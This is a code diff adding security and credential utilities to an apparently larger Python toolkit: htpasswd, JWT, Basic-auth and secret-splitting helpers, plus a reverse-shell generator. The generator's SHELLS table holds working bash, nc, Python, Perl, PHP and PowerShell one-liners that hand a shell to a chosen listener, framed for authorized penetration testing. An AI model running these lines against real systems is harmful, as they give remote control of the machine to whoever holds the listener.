@@ -1,4 +1,7 @@
 import base64
+import hashlib
+import hmac
+import json
 import math
 import os
 import re
@@ -246,3 +249,158 @@ EDITOR_PRESETS = {
     "shell": [("*.{sh,bash,zsh}", "space", 4), ("*.{yml,yaml,json}", "space", 2)],
 }
 
+
+
+def _apr1(password: bytes, salt: bytes) -> str:
+    ctx = hashlib.md5(password + b"$apr1$" + salt)
+    final = hashlib.md5(password + salt + password).digest()
+    i = len(password)
+    while i > 0:
+        ctx.update(final[:min(16, i)])
+        i -= 16
+    i = len(password)
+    while i:
+        ctx.update(bytes([0]) if i & 1 else password[:1])
+        i >>= 1
+    final = ctx.digest()
+    for n in range(1000):
+        c = hashlib.md5()
+        c.update(password if n & 1 else final[:16])
+        if n % 3:
+            c.update(salt)
+        if n % 7:
+            c.update(password)
+        c.update(final[:16] if n & 1 else password)
+        final = c.digest()
+    itoa = "./0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz"
+    out = ""
+    for a, b, c in ((0, 6, 12), (1, 7, 13), (2, 8, 14), (3, 9, 15), (4, 10, 5)):
+        v = (final[a] << 16) | (final[b] << 8) | final[c]
+        for _ in range(4):
+            out += itoa[v & 0x3f]
+            v >>= 6
+    v = final[11]
+    out += itoa[v & 0x3f] + itoa[(v >> 6) & 0x3f]
+    return f"$apr1${salt.decode()}${out}"
+
+
+@tool("htpasswd-make", "wicket", "htpasswd line", "generate",
+      "Make a line for an Apache/nginx .htpasswd file: the apr1 (MD5) or SHA-1 format. Audit an existing file with the security htpasswd tool",
+      line("user", "Username"), text("password", "Password"), choice("algo", "Format", "apr1 (MD5)", "SHA-1"))
+def htpasswd(user, password, algo):
+    u = required(user, "username")
+    if ":" in u:
+        raise ToolError("A username cannot contain a colon")
+    pw = required(password, "password").encode()
+    if algo.startswith("SHA"):
+        digest = base64.b64encode(hashlib.sha1(pw).digest()).decode()
+        return f"{u}:{{SHA}}{digest}"
+    salt = "".join(secrets.choice("./0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz") for _ in range(8))
+    return f"{u}:{_apr1(pw, salt.encode())}"
+
+
+@tool("jwt-sign", "notary", "Mint a JWT", "generate",
+      "Build and sign a JSON Web Token with HMAC (HS256/384/512) for testing your own API — paste a claims object and a secret",
+      text("claims", "Claims as JSON", '{"sub": "test", "role": "admin"}'), text("secret", "Signing secret"),
+      choice("alg", "Algorithm", "HS256", "HS384", "HS512"))
+def jwt_sign(claims, secret, alg):
+    try:
+        payload = json.loads(required(claims, "claims"))
+    except json.JSONDecodeError as e:
+        raise ToolError(f"Claims must be valid JSON: {e}") from None
+    if not isinstance(payload, dict):
+        raise ToolError("Claims must be a JSON object, e.g. {\"sub\": \"x\"}")
+    sec = required(secret, "secret").encode()
+    digestmod = {"HS256": hashlib.sha256, "HS384": hashlib.sha384, "HS512": hashlib.sha512}[alg]
+
+    def b64(b):
+        return base64.urlsafe_b64encode(b).rstrip(b"=").decode()
+    header = b64(json.dumps({"alg": alg, "typ": "JWT"}, separators=(",", ":")).encode())
+    body = b64(json.dumps(payload, separators=(",", ":")).encode())
+    signing_input = f"{header}.{body}".encode()
+    sig = b64(hmac.new(sec, signing_input, digestmod).digest())
+    return f"{header}.{body}.{sig}\n\nVerify or decode it with the jwt tool. Anyone with the secret can forge tokens — use a long, random one."
+
+
+@tool("basic-auth", "credential", "HTTP Basic auth", "generate",
+      "Build an Authorization: Basic header from a username and password, and decode one back — for API testing",
+      text("data", "user:pass, or a Base64 string to decode"), choice("mode", "Direction", "encode", "decode"))
+def basic_auth(data, mode):
+    s = required(data, "input").strip()
+    if mode == "decode":
+        token = s.split()[-1]
+        try:
+            dec = base64.b64decode(token, validate=True).decode(errors="replace")
+        except Exception:
+            raise ToolError("That is not a valid Base64 Basic-auth token") from None
+        user, _, pw = dec.partition(":")
+        return f"user: {user}\npassword: {pw}"
+    if ":" not in s:
+        raise ToolError("Give it as user:pass")
+    token = base64.b64encode(s.encode()).decode()
+    return f"Authorization: Basic {token}\n\ncurl -H 'Authorization: Basic {token}' https://example.com"
+
+
+SHELLS = {
+    "bash": "bash -i >& /dev/tcp/{h}/{p} 0>&1",
+    "bash (base64)": "echo {b64}|base64 -d|bash",
+    "sh": "sh -i >& /dev/tcp/{h}/{p} 0>&1",
+    "nc (mkfifo)": "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc {h} {p} >/tmp/f",
+    "python": "python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"{h}\",{p}));[os.dup2(s.fileno(),f) for f in(0,1,2)];subprocess.call([\"/bin/sh\",\"-i\"])'",
+    "perl": "perl -e 'use Socket;$i=\"{h}\";$p={p};socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/sh -i\");'",
+    "php": "php -r '$s=fsockopen(\"{h}\",{p});exec(\"/bin/sh -i <&3 >&3 2>&3\");'",
+    "powershell": "powershell -nop -c \"$c=New-Object Net.Sockets.TCPClient('{h}',{p});$s=$c.GetStream();[byte[]]$b=0..65535|%{{0}};while(($i=$s.Read($b,0,$b.Length)) -ne 0){{;$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$sb=([text.encoding]::ASCII).GetBytes($r);$s.Write($sb,0,$sb.Length);$s.Flush()}}\"",
+}
+
+
+@tool("reverse-shell", "callback", "Reverse shell lines", "generate",
+      "Reverse-shell one-liners for a listener you control, in the main languages — for authorized penetration testing. Start a listener with: nc -lvnp <port>",
+      line("host", "Your listener IP (LHOST)", "10.0.0.1"), line("port", "Your listener port (LPORT)", "4444"),
+      choice("shell", "Language", *SHELLS), choice("allowed", "This is for a system I am authorized to test", "no", "yes"))
+def reverse_shell(host, port, shell, allowed):
+    if allowed != "yes":
+        raise ToolError("Reverse shells are for authorized tests only. Set the permission field to yes to confirm.")
+    h = required(host, "host").strip()
+    if not re.fullmatch(r"[A-Za-z0-9.\-:]+", h):
+        raise ToolError("Host should be an IP or name")
+    p = required(port, "port").strip()
+    if not p.isdigit() or not 1 <= int(p) <= 65535:
+        raise ToolError("Port must be 1-65535")
+    tmpl = SHELLS[shell]
+    if "{b64}" in tmpl:
+        payload = base64.b64encode(f"bash -i >& /dev/tcp/{h}/{p} 0>&1".encode()).decode()
+        line_out = tmpl.format(b64=payload)
+    else:
+        line_out = tmpl.replace("{h}", h).replace("{p}", p)
+    return f"Listener:  nc -lvnp {p}\n\n{shell}:\n{line_out}\n\nFor authorized testing only."
+
+
+@tool("secret-split", "shards", "Split a secret", "generate",
+      "Split a secret into several random shares that reveal nothing on their own and only reconstruct it when XORed all together (a simple all-or-nothing scheme)",
+      text("data", "The secret, or shares (hex) to recombine"), line("shares", "How many shares to make", "3"),
+      choice("mode", "Mode", "split", "combine"))
+def secret_split(data, shares, mode):
+    s = required(data, "input")
+    if mode == "combine":
+        parts = [bytes.fromhex(x.strip()) for x in s.split() if x.strip()]
+        if len(parts) < 2 or len({len(p) for p in parts}) != 1:
+            raise ToolError("Give two or more equal-length hex shares, one per line")
+        import functools
+        out = functools.reduce(lambda x, y: bytes(a ^ b for a, b in zip(x, y)), parts)
+        try:
+            return "Recombined secret:\n\n" + out.decode()
+        except UnicodeDecodeError:
+            return "Recombined bytes (not text):\n\n" + out.hex()
+    try:
+        n = int(shares)
+    except ValueError:
+        raise ToolError("Shares must be a whole number") from None
+    if not 2 <= n <= 16:
+        raise ToolError("Make between 2 and 16 shares")
+    import functools
+    data_bytes = s.encode()
+    rand = [secrets.token_bytes(len(data_bytes)) for _ in range(n - 1)]
+    last = bytes(b ^ functools.reduce(lambda x, y: x ^ y, (r[i] for r in rand), 0) for i, b in enumerate(data_bytes))
+    all_shares = rand + [last]
+    return (f"{n} shares (all are needed to recover the secret):\n\n" + "\n".join(sh.hex() for sh in all_shares) +
+            "\n\nRecombine with: secret-split mode=combine, pasting every share.")
